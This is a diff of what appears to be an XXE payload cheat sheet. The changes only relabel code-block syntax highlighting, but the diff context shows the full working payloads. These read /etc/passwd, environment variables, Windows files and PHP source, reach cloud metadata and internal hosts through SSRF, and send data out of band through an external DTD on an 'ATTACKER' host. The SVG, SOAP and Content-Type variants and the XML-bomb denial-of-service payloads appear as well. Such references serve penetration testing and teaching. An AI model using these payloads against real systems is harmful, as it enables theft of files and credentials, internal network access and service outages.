@@ -40,31 +40,31 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 <summary>File Retrieval</summary>
 
 {% code title="Read /etc/passwd" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="Read hostname" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="Read environment variables" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="Windows" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="PHP" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><data>&xxe;</data>
 ```
 {% endcode %}
@@ -76,19 +76,19 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 <summary>SSRF via XXE</summary>
 
 {% code title="AWS metadata via XXE" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="Internal port scan" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://127.0.0.1:8080/">]><data>&xxe;</data>
 ```
 {% endcode %}
 
 {% code title="Access internal services" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://internal-host/admin">]><data>&xxe;</data>
 ```
 {% endcode %}
@@ -100,7 +100,7 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 <summary>Blind XXE (OOB)</summary>
 
 {% code title="External DTD for OOB exfil" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://ATTACKER/evil.dtd">%dtd;]><data>&send;</data>
 ```
 {% endcode %}
@@ -116,13 +116,13 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 {% endcode %}
 
 {% code title="Blind detection (HTTP callback)" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://ATTACKER/canary">%xxe;]><data>test</data>
 ```
 {% endcode %}
 
 {% code title="OOB with parameter entity" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % file SYSTEM "file:///etc/hostname"><!ENTITY % dtd SYSTEM "http://ATTACKER/evil.dtd">%dtd;]><data>&send;</data>
 ```
 {% endcode %}
@@ -134,13 +134,13 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 <summary>XXE in Different Contexts</summary>
 
 {% code title="XXE via SVG upload" overflow="wrap" %}
-```text
+```html
 <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><image xlink:href="file:///etc/hostname"/></svg>
 ```
 {% endcode %}
 
 {% code title="XXE via Content-Type change" overflow="wrap" %}
-```text
+```http
 Content-Type: text/xml
 
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>
@@ -148,7 +148,7 @@ Content-Type: text/xml
 {% endcode %}
 
 {% code title="XXE in SOAP request" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><soap:Envelope xmlns:soap="..."><soap:Body><data>&xxe;</data></soap:Body></soap:Envelope>
 ```
 {% endcode %}
@@ -160,13 +160,13 @@ Content-Type: text/xml
 <summary>Denial of Service</summary>
 
 {% code title="Billion laughs (XML bomb) — use responsibly" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">]><data>&lol3;</data>
 ```
 {% endcode %}
 
 {% code title="Read infinite random data" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "/dev/urandom">]><data>&xxe;</data>
 ```
 {% endcode %}
